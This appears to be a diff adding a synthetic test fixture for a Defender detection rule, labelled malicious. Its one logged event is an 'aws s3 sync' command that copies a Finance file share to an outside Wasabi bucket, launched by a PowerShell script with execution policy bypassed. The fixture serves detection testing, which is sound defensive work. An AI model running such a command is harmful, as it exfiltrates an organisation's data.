@@ -1,0 +1,25 @@
+{
+  "synthetic": true,
+  "source": "synthetic; https://ransom-isac.org/blog/eclipse-ransomware-an-affiliates-directory/ ; https://docs.wasabi.com/docs/how-do-i-use-aws-cli-with-wasabi ; https://docs.aws.amazon.com/sdkref/latest/guide/feature-ss-endpoints.html ; https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-deviceprocessevents-table ; https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-devicenetworkevents-table",
+  "platform": "defender",
+  "table": "DeviceProcessEvents",
+  "label": "malicious",
+  "variant": "Orchestrator syncs a UNC share to a per-victim bucket on Wasabi (report 3.6)",
+  "expect_alert": true,
+  "result": "not run (no KQL runner in this repo). Python mirror of the rule logic applied to these events: alert, matches expectation",
+  "events": [
+    {
+      "_table": "DeviceProcessEvents",
+      "Timestamp": "2026-12-02T01:00:00Z",
+      "DeviceId": "synthetic-fs02",
+      "DeviceName": "fs02.corp.example",
+      "FileName": "aws.exe",
+      "FolderPath": "C:\\Program Files\\Amazon\\AWSCLIV2\\aws.exe",
+      "ProcessCommandLine": "aws.exe s3 sync \"\\\\fs02\\Shares\\Finance\" s3://victim-bucket-2/SHARES/ --endpoint-url=https://s3.wasabisys.com --exclude \"*.exe\" --exclude \"*.mp4\"",
+      "InitiatingProcessFileName": "powershell.exe",
+      "InitiatingProcessCommandLine": "powershell.exe -ep bypass -f C:\\ProgramData\\b\\{victim}_backup.ps1",
+      "InitiatingProcessParentFileName": "svchost.exe",
+      "AccountName": "system"
+    }
+  ]
+}
